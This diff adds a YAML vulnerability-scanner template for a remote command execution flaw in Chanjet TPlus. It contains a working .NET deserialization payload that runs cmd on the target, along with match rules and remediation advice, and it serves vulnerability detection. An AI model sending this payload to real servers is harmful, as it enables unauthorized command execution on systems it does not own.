@@ -1,0 +1,144 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0344
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /tplus/ajaxpro/Ufida.T.CodeBehind._PriorityLevel,App_Code.ashx?method=GetStoreWarehouseByStore
+    Headers: |-
+      X-Ajaxpro-Method: GetStoreWarehouseByStore
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      {
+        "storeID":{
+          "__type":"System.Windows.Data.ObjectDataProvider, PresentationFramework, Version=4.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35",
+          "MethodName":"Start",
+          "ObjectInstance":{
+            "__type":"System.Diagnostics.Process, System, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089",
+            "StartInfo":{
+              "__type":"System.Diagnostics.ProcessStartInfo, System, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089",
+              "FileName":"cmd",
+              "Arguments":"/c whoami > test1.txt"
+            }
+          }
+        }
+      }
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      nt authority
+      desktop-
+      administrator
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 畅捷通TPlus-App_Code.ashx存在远程命令执行漏洞
+    Description: |-
+      ```
+      POST /tplus/ajaxpro/Ufida.T.CodeBehind._PriorityLevel,App_Code.ashx?method=GetStoreWarehouseByStore HTTP/1.1
+      User-Agent: Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 6.1)
+      Accept-Encoding: gzip, deflate
+      Accept: text/html, image/gif, image/jpeg, *; q=.2, */*; q=.2
+      Connection: close
+      Host: 127.0.0.1
+      X-Ajaxpro-Method: GetStoreWarehouseByStore
+      Content-Type: application/x-www-form-urlencoded
+      Content-Length: 570
+
+      {
+        "storeID":{
+          "__type":"System.Windows.Data.ObjectDataProvider, PresentationFramework, Version=4.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35",
+          "MethodName":"Start",
+          "ObjectInstance":{
+            "__type":"System.Diagnostics.Process, System, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089",
+            "StartInfo":{
+              "__type":"System.Diagnostics.ProcessStartInfo, System, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089",
+              "FileName":"cmd",
+              "Arguments":"/c whoami > test1.txt"
+            }
+          }
+        }
+      }
+      ```
+
+      写入文件路径：http://127.0.0.1/tplus/test1.txt
+      响应体出现 `whoami` 输出（Windows 账户名）——命令执行结果回显，是硬证据。
+      回显特征较短，若页面本身含相同字样可能误报（请人工复核命中证据）；无回显的目标应改用反连（oob）类模版。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 禁止把用户输入拼接进命令执行函数（`system/exec/ProcessBuilder`）；使用参数数组形式调用、对输入做白名单校验；Web 进程降权运行。
+    AffectedProducts: 指纹：app="畅捷通-TPlus"
+  en:
+    Name: Chanjet TPlus-App_Code.ashx Remote Command Execution
+    Description: |-
+      ```
+      POST /tplus/ajaxpro/Ufida.T.CodeBehind._PriorityLevel,App_Code.ashx?method=GetStoreWarehouseByStore HTTP/1.1
+      User-Agent: Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 6.1)
+      Accept-Encoding: gzip, deflate
+      Accept: text/html, image/gif, image/jpeg, *; q=.2, */*; q=.2
+      Connection: close
+      Host: 127.0.0.1
+      X-Ajaxpro-Method: GetStoreWarehouseByStore
+      Content-Type: application/x-www-form-urlencoded
+      Content-Length: 570
+
+      {
+        "storeID":{
+          "__type":"System.Windows.Data.ObjectDataProvider, PresentationFramework, Version=4.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35",
+          "MethodName":"Start",
+          "ObjectInstance":{
+            "__type":"System.Diagnostics.Process, System, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089",
+            "StartInfo":{
+              "__type":"System.Diagnostics.ProcessStartInfo, System, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089",
+              "FileName":"cmd",
+              "Arguments":"/c whoami > test1.txt"
+            }
+          }
+        }
+      }
+      ```
+
+      Written file path: http://127.0.0.1/tplus/test1.txt
+      The response body contains `whoami` output (a Windows account name) — command execution result echo, which is hard evidence.
+      The echo signature is short and may cause false positives if the page itself contains the same text (please manually review the matched evidence); targets without echo should use callback (OOB) templates instead.
+    Solution: Do not concatenate user input into command execution functions (`system/exec/ProcessBuilder`); invoke with argument arrays and validate input against a whitelist; run the web process with reduced privileges.
+    AffectedProducts: 'Fingerprint: app="畅捷通-TPlus"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
